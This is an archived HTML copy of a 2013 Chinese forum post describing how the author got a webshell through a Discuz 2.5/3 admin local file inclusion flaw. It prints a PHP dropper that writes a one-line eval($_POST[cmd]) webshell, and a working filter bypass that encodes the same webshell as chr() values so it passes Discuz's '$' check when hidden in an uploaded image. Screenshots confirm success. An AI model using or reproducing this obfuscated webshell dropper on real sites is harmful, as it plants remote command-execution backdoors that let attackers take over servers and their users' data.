@@ -1,0 +1,155 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>对最近那个discuz2.5、3后台包含漏洞拿shell的实例测试操作</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>对最近那个discuz2.5、3后台包含漏洞拿shell的实例测试操作</h1>
+
+<div class="meta">
+
+作者：loversorry
+
+<br>
+
+发布时间：2013-06-15 10:57:50
+
+<br>
+
+浏览：6609
+
+&nbsp;&nbsp;
+
+评论：20
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">对最近那个discuz2.5、3后台包含漏洞拿shell的实例测试操作</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-06-15 10:57:50</span>
+<span class="meta_comments"><a href="articles-23156.html#comments">20</a></span>
+                        <span class="meta_author"><a href="members-profile-6294.html" title="loversorry" rel="author" class="article-meta-data"><i class="fa fa-user"></i>loversorry</a></span>
+                        <span class="meta_eyes">6609</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+前段时间dz又爆出了一个本地包含漏洞，拿到管理员权限后就可以拿webshell了。具体我就不说了，网上到处都是了。随便丢个链接：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fhi.baidu.com%2Fwwwwww%2Fitem%2F0f5e034565820603e835048e" target="_blank">http://hi.baidu.com/wwwwww/item/0f5e034565820603e835048e</a>。<br>
+<br>
+今天刚好有个环境，就想来试试。最初一切都顺利，可以成功包含robots.txt、boot.ini等：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1306/130615105478082d0581ae7aea.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1306/130615105478082d0581ae7aea.jpg" class="size-full visible animated" width="480px"></a></div><br>
+但我上传了带有如下代码的图片上去，结果确失败了：<br>
+&lt;?php fputs(fopen('loversorry.php','w'),'&lt;?php eval($_POST[cmd])?&gt;');?&gt;<br>
+后来进一步看，好像所有的php代码都失败，感觉dz应该具有过滤。第一想法是找到代码看看。这里实际dz已经为我们提供了方便，直接包含一个不存在的文件，dz会把错误的调用栈显示出来。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1306/130615105409e488fc8f25103e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1306/130615105409e488fc8f25103e.jpg" class="size-full visible animated" width="480px"></a></div><br>
+虽然有了调用路径，但顺着走下去还是感觉头昏脑胀。最终走到class_template.php，基本晕菜了。看来要把整个脉络理清楚不花个几天的时间是不可能的，这里我也就休闲下，不可能这样搞下去。虽然不知道点找对了没有，但function parse_template中的一些代码更加坚定了我的判断，Dz在后面肯定有过滤的：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1306/130615105491ba7ac1d289ce26.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1306/130615105491ba7ac1d289ce26.jpg" class="size-full visible animated" width="480px"></a></div><br>
+于是为便易行事，决定不在代码里绕了，开始走捷径测试吧。<br>
+其实测起来很简单，一开始被我想复杂了，还在代码里绕了半天。测试发现只要被包含的文件里面有“$”，就会失败。所以包含正常的php肯定是失败的。<br>
+<br>
+找到原因就简单了，把代码改一下，变为：<br>
+&lt;?php fputs(fopen('loversorry.php','w'),chr(60).chr(63).chr(112).chr(104).chr(112).chr(32).chr(101).chr(118).chr(97).chr(108).chr(40).chr(36).chr(95).chr(80).chr(79).chr(83).chr(84).chr(91).chr(99).chr(109).chr(100).chr(93).chr(41).chr(63).chr(62));?&gt;<br>
+在网站根目录写一个一句话。找个图片在后面家加进去：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1306/1306151054b194dd47991e57f8.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1306/1306151054b194dd47991e57f8.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+果然终于成功了：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1306/1306151054ad509dbeb0eac1c6.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1306/1306151054ad509dbeb0eac1c6.jpg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/62/94_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6294.html"><span>loversorry</span></a><span class="posts">22篇文章</span><span class="posts">574篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
